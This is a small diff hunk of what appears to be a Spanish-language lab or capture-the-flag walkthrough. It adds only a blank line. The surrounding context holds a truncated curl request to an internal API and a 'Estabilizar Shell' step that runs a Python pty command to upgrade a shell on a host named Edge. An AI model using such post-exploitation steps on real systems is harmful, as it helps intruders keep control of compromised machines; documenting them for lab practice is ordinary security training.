@@ -241,6 +241,7 @@ curl -s -X POST http://172.25.1.10/api/reports/generator \
 ---
 <h1 align="center">[Estabilizar Shell]</h1>
 **En Edge:**
+
 ```bash
 python3 -c 'import pty; pty.spawn("/bin/bash")'
 ```
